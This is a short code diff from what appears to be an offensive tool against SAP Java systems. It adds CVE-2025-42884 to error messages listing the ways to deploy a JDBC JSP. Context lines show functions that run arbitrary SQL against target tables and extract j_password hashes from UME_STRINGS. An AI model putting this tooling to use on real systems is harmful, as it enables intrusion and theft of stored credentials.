@@ -401,7 +401,8 @@ def download_java_table(node: SAPNode, table: str, fields: str = "",
     if not jsp_url:
         return {"success": False,
                 "error": "Could not deploy JDBC JSP (need CVE-2025-31324, "
-                         "GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"}
+                         "CVE-2025-42884, GW SAPXPG, SAPControl OSExecute pivot, "
+                         "or UME admin cred)"}
     cols = fields.strip() if fields else "*"
     sql = f"SELECT {cols} FROM {table}"
     if where.strip():
@@ -440,7 +441,8 @@ def extract_java_password_hashes(node: SAPNode) -> dict:
     if not jsp_url:
         return {"success": False,
                 "error": "Could not deploy JDBC JSP "
-                         "(need CVE-2025-31324, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"}
+                         "(need CVE-2025-31324, CVE-2025-42884, GW SAPXPG, "
+                         "SAPControl OSExecute pivot, or UME admin cred)"}
 
     print(f"[*] {node.sid}: Step 2/3 — query UME_STRINGS for j_password rows")
     print(f"[*] {node.sid}:   SQL: {_jdb.UME_HASH_QUERY}")
